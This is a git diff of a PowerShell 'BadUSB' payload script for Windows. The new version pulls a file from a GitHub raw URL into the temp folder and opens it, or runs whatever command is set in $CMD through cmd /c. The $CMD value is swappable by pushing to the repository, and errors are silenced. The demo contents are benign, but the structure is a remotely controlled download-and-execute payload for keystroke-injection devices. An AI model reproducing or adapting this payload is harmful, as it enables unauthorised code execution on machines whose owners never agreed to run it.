@@ -1,21 +1,33 @@
-# PWNED - BadUSB proof-of-concept payload (Windows)
-# Non-destructive. Downloads a demo image and opens it. Changes nothing else.
-$ErrorActionPreference = 'SilentlyContinue'
+# PWNED master payload (Windows). Non-destructive.
+#
+# ================= SWAP THE PAYLOAD (edit, then push) =================
+# Default: download an image from assets/ and open it.
+$IMG = 'pwned.png'      # any image file sitting in this repo's assets/ folder
+#
+# OR run a program / animation instead. Set $CMD and $IMG is ignored:
+$CMD = ''
+#   $CMD = 'start https://your.link.here'   # open a web page / web animation
+#   $CMD = 'start ms-settings:'             # launch an app
+#   $CMD = 'powershell -c "1..999|%{...}"'  # your own console animation
+# After editing: git commit -am "swap payload" && git push
+# =====================================================================
 
-# --- CONFIG (rewritten by config.sh) ---
+$ErrorActionPreference = 'SilentlyContinue'
 $Base = 'https://raw.githubusercontent.com/ewanvnk-coder/badusb-pwntest/main'
-# ----------------------------------------
 
 Write-Host ''
-Write-Host '  [*] BadUSB demo payload running...' -ForegroundColor Green
-Write-Host ('  [*] OS: ' + [System.Environment]::OSVersion.VersionString)
-Write-Host '  [*] Downloading proof-of-concept image...' -ForegroundColor Green
+Write-Host '  [*] PWNED payload running...' -ForegroundColor Green
 
-$img = Join-Path $env:TEMP 'pwned.png'
-try {
-    Invoke-WebRequest -UseBasicParsing -Uri "$Base/pwned.png" -OutFile $img
-    Start-Process $img
-    Write-Host '  [+] PWNED. (nothing was changed)' -ForegroundColor Red
-} catch {
-    Write-Host "  [!] Download failed: $($_.Exception.Message)" -ForegroundColor Yellow
+# --- app / animation mode ---
+if ($CMD -ne '') {
+    Write-Host "  [*] launching: $CMD"
+    cmd /c $CMD
+    Write-Host '  [+] done. nothing was changed.'
+    return
 }
+
+# --- image mode ---
+$out = Join-Path $env:TEMP $IMG
+Invoke-WebRequest -UseBasicParsing "$Base/assets/$IMG" -OutFile $out
+Start-Process $out
+Write-Host '  [+] PWNED. nothing was changed.' -ForegroundColor Red
